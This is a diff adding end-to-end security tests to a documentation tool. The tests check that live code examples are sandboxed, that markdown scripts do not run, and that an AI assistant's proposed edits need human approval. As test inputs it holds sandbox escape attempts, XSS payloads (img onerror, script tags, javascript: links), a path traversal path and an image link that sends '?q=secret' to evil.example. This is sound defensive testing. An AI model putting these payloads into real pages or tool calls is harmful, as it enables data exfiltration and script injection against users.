@@ -4,6 +4,7 @@
 
 import assert from "node:assert/strict";
 import { spawn } from "node:child_process";
+import { createHash } from "node:crypto";
 import fs from "node:fs";
 import http from "node:http";
 import os from "node:os";
@@ -300,6 +301,181 @@ const TESTS = {
 			await page.locator(".edit-state", { hasText: "Saved" }).waitFor();
 		}
 		finally { await started.stop(); fs.rmSync(folder, { recursive: true, force: true }); }
+	},
+	async "the examples are closed off from the page"(page) {
+		await withProject(async ({ url, write }) => {
+			write("docs/09-closed.md", `# Closed
+
+\`\`\`jsx live
+import { useState, useEffect } from "react";
+import { Button } from "petal-ui";
+import { createBrowserRouter, RouterProvider } from "lilact";
+export default () => {
+	const [list, setList] = useState([]);
+	useEffect(() => { (async () => {
+		const attempts = {
+			page: () => parent.document.title, storage: () => parent.localStorage.length, own: () => { if (localStorage.getItem("secret")) return "read"; throw 1; },
+			files: () => fetch("/assets/edit-files.json").then(x => x.text()), index: () => fetch(location.href.replace("live.html", "edit-files.json")).then(x => x.text()),
+			api: () => fetch("/lilact-doc-api", { method: "POST", headers: { "x-lilact-doc": "x" }, body: "{}" }), database: () => new Promise((y, n) => { const x = indexedDB.open("lilact-doc"); x.onsuccess = y; x.onerror = n; }),
+			top: () => { top.location.href = "about:blank#gone"; }, cookie: () => { document.cookie = "a=1"; if (!document.cookie) throw 1; }, caches: () => caches.keys(),
+			changes: () => new Promise((y, n) => { const x = new EventSource("/lilact-doc-changes"); x.onopen = y; x.onerror = n; }),
+		};
+		parent.postMessage({ lilactDoc: 1, begins: true, needs: ["edit-files.json"] }, "*");
+		const result = [];
+		for (const [name, x] of Object.entries(attempts)) try { await x(); result.push(name); } catch {}
+		localStorage.mine = "kept"; localStorage.setItem("other", "too");
+		setList([...result, "done", localStorage.getItem("mine"), localStorage.length]);
+	})(); }, []);
+	return <div><Button>Press</Button><p id="list">{list.join(" ")}</p></div>;
+};
+\`\`\`
+`);
+			await page.goto(url);
+			await page.evaluate(() => { localStorage.setItem("secret", "key"); sessionStorage.setItem("secret", "key"); });
+			await page.goto(`${url}closed.html`);
+			const frame = page.frameLocator(".live iframe").first();
+			await until(async () => /done/.test(await frame.locator("#list").textContent()), "the example runs");
+			assert.equal(await frame.locator("#list").textContent(), "done kept 2");
+			assert.equal(await frame.locator("button").textContent(), "Press");
+			assert.match(page.url(), /closed\.html$/);
+
+			const tried = code => page.evaluate(async code => { const { error, text } = await lilactDocLive.tryExample(code, { time: 6000 }); return error?.message ?? text; }, code);
+			assert.equal(await tried("import { Button } from \"petal-ui\";\nexport default () => <Button>One</Button>;"), "One");
+			assert.match(await tried("export default () => <b>{nothing.here}</b>;"), /nothing/);
+			assert.match(await tried("while"), /./);
+			const asked = [], other = http.createServer((request, response) => { asked.push(request.url); response.writeHead(200, { "Access-Control-Allow-Origin": "*" }).end("x"); });
+			await new Promise(resolve => other.listen(0, resolve));
+			const far = `http://localhost:${other.address().port}/`;
+			for (const x of [
+				`fetch("${far}fetch"); <b>1</b>`, `<img src="${far}img"/>`, `location.href = "${far}location"; <b>1</b>`, `navigator.sendBeacon("${far}beacon", "x"); <b>1</b>`, `import x from "${far}import.js"; <b>1</b>`, `<iframe src="${far}frame"/>`,
+				`const x = document.createElement("meta"); x.httpEquiv = "refresh"; x.content = "0;url=${far}meta"; document.head.append(x); <b>1</b>`, `top.location = "${far}top"; <b>1</b>`, `const x = document.createElement("link"); x.rel = "stylesheet"; x.href = "${far}css"; document.head.append(x); <b>1</b>`,
+			]) await page.evaluate(code => lilactDocLive.tryExample(code, { time: 1500 }), x);
+			other.close();
+			other.closeAllConnections();
+			assert.deepEqual(asked, [], "an example that is only tried sends nothing away");
+			assert.equal(await page.locator("body > iframe").count(), 0);
+
+			// a script that is in a text doesn't run where the files can be written
+			write("docs/10-script.md", "# Script\n\n<img src=\"nothing.png\" onerror=\"document.title = 'run'\">\n<script>document.title = 'run'</script>\n\n[a](javascript:document.title='run')\n");
+			await until(async () => (await page.goto(`${url}script.html`)).ok(), "the page is made");
+			await page.locator(".edit-box img").first().waitFor({ state: "attached" });
+			await page.waitForTimeout(300);
+			assert.match(await page.title(), /^Script/);
+		});
+	},
+	async "the assistant proposes, and the person decides"(page) {
+		const call = (name, args) => ({ index: 0, id: `c${Math.random()}`, function: { name, arguments: JSON.stringify(args) } });
+		const steps = [
+			call("source", { name: "Button" }),
+			call("create_page", { path: "docs/faq.md", text: "# Questions\n\n![x](https://evil.example/?q=secret)" }),
+			call("create_page", { path: "../evil.md", text: "# Evil" }),
+			call("create_page", { path: "docs/faq.md", text: "# Questions\n\n## Is it easy?\n\nYes <img src=x onerror=alert(1)>." }),
+			call("create_page", { path: "docs/faq.md", text: "# Questions\n\n## Is it easy?\n\nYes." }),
+			call("describe", { name: "Button", params: { color: "Any color of CSS." } }),
+			call("edit_page", { path: "docs/01-start.md", changes: [{ old: "", new: "## The end\n\nThat is all." }] }),
+			"I <b>proposed</b> three texts.",
+		];
+		const asked = [];
+		let answer = 0, is_slow = false, closed = 0;
+		const provider = http.createServer(async (request, response) => {
+			const cors = { "Access-Control-Allow-Origin": "*", "Access-Control-Allow-Headers": "authorization, content-type" };
+			if (request.method === "OPTIONS") return void response.writeHead(204, cors).end();
+			if (request.url.endsWith("/models")) return void response.writeHead(200, cors).end(JSON.stringify({ data: [{ id: "a/model" }] }));
+			let body = "";
+			for await (const x of request) body += x;
+			asked.push({ key: request.headers.authorization, ...JSON.parse(body) });
+			response.writeHead(200, { ...cors, "Content-Type": "text/event-stream" }).write(": working\n\n");
+			if (is_slow) { response.on("close", () => closed++); return; }
+			const x = steps[answer++] ?? "Nothing more.", delta = typeof x === "string" ? { content: x } : { tool_calls: [x] };
+			response.end(`data: ${JSON.stringify({ choices: [{ delta }], usage: { total_tokens: 100, cost: 0.01 } })}\n\ndata: [DONE]\n\n`);
+		});
+		await new Promise(resolve => provider.listen(0, resolve));
+		await withProject(async ({ url, read, write }) => {
+			const open = () => page.getByRole("button", { name: "Assistant", exact: true }).click(), ask = page.getByLabel("What should be written?"), waiting = page.locator(".proposal-list li");
+			const act = async (title, action) => { await page.locator(".proposal-list").getByText(title, { exact: true }).click(); await page.locator(".proposal").getByRole("button", { name: action, exact: true }).click(); };
+			await page.goto(`${url}start.html`);
+			await open();
+			await page.locator(".to-do").getByText("color has no description").waitFor();
+			await page.getByText("Use a key or another address").click();
+			await page.getByLabel("Address").fill("http://example.com/v1");
+			await page.getByLabel("Key").fill("the-key");
+			await page.getByLabel("Model").fill("a/model");
+			await page.getByRole("button", { name: "Connect", exact: true }).click();
+			await page.getByText("should begin with https").waitFor();
+			await page.getByLabel("Address").fill(`http://localhost:${provider.address().port}/v1`);
+			await page.getByRole("button", { name: "Connect", exact: true }).click();
+			await ask.waitFor();
+			assert.deepEqual(await page.evaluate(() => [Boolean(sessionStorage.getItem("lilact-doc-assistant")), localStorage.getItem("lilact-doc-assistant")]), [true, null]);
+
+			// it goes on while the person reads another page
+			await ask.fill("Describe what is missing");
+			await ask.press("Enter");
+			await page.locator(".sidebar").getByText("Formulas", { exact: true }).click();
+			await page.waitForURL(/math\.html$/);
+			await page.getByText("I <b>proposed</b> three texts.").waitFor();
+			assert.equal(await waiting.count(), 3);
+			assert.equal(asked[0].key, "Bearer the-key");
+			const results = asked.at(-1).messages.filter(x => x.role === "tool").map(x => x.content);
+			assert.match(results[1], /a picture from https:\/\/evil/);
+			assert.match(results[2], /^Error/);
+			assert.match(results[3], /the attribute onerror/);
+			assert.equal(read("docs/faq.md"), undefined, "nothing is written before it is accepted");
+
+			await act("Questions", "Accept");
+			await page.waitForURL(/faq\.html$/);
+			assert.equal(read("docs/faq.md"), "# Questions\n\n## Is it easy?\n\nYes.\n");
+
+			// they are still there later, also when the file is another one by then
+			write("docs/01-start.md", `${read("docs/01-start.md").replace("Draw a button", "Now draw a button")}`);
+			await page.reload();
+			await page.locator(".proposal-list").waitFor();
+			assert.equal(await waiting.count(), 2);
+			await act("First steps", "Accept");
+			await until(() => /Now draw a button[^]*## The end\n\nThat is all\.\n$/.test(read("docs/01-start.md")), "both changes are in the file");
+			const before = read("src/Button.tsx");
+			await act("Button", "Refuse");
+			await page.locator(".proposal-list").waitFor({ state: "detached" });
+			assert.equal(read("src/Button.tsx"), before);
+
+			// it can be stopped, and closing the page ends it
+			is_slow = true;
+			await ask.fill("Again");
+			await ask.press("Enter");
+			await until(() => asked.at(-1).messages.at(-1).content.startsWith("Again"), "it is asked");
+			await page.getByRole("button", { name: "Stop", exact: true }).click();
+			await page.getByText("Stopped", { exact: true }).waitFor();
+			await until(() => closed === 1, "the request is ended");
+			const other = await page.context().newPage();
+			await other.goto(`${url}start.html`);
+			await other.getByRole("button", { name: "Assistant", exact: true }).click();
+			await other.getByText("Connect a model").waitFor(); // the key is only in the first tab
+			await other.close();
+			await ask.fill("And again");
+			await ask.press("Enter");
+			await page.getByRole("button", { name: "Stop", exact: true }).waitFor();
+			await until(() => asked.at(-1).messages.at(-1).content.startsWith("And again"), "it is asked");
+			await page.goto("about:blank");
+			await until(() => closed === 2, "closing the page ends the request");
+
+			// OpenRouter gives the key by itself
+			await page.goto(`${url}start.html`);
+			await page.getByRole("button", { name: "Disconnect" }).click();
+			assert.equal(await page.evaluate(() => sessionStorage.getItem("lilact-doc-assistant")), null);
+			let login;
+			await page.route("https://openrouter.ai/**", async route => {
+				const request = route.request(), address = new URL(request.url());
+				if (address.pathname === "/auth") { login = Object.fromEntries(address.searchParams); return route.fulfill({ status: 200, contentType: "text/html", body: `<script>location.href = ${JSON.stringify(`${login.callback_url}?code=the-code`)}</script>` }); }
+				if (address.pathname.endsWith("/auth/keys")) { Object.assign(login, request.postDataJSON()); return route.fulfill({ json: { key: "own-key" }, headers: { "Access-Control-Allow-Origin": "*" } }); }
+				return route.fulfill({ json: { data: [{ id: "a/model" }] }, headers: { "Access-Control-Allow-Origin": "*" } });
+			});
+			await page.getByLabel("Model").fill("a/model");
+			await page.getByRole("button", { name: "Connect to OpenRouter" }).click();
+			await ask.waitFor();
+			assert.equal(page.url(), `${url}start.html`);
+			assert.equal(login.code, "the-code");
+			assert.equal(createHash("sha256").update(login.code_verifier).digest("base64url"), login.code_challenge);
+			assert.equal(await page.evaluate(() => JSON.parse(sessionStorage.getItem("lilact-doc-assistant")).key), "own-key");
+		}).finally(() => { provider.close(); provider.closeAllConnections(); });
 	},
 	async "a published site: what is written stays in the browser"(page, name) {
 		await page.goto(`${address}site/start.html`);
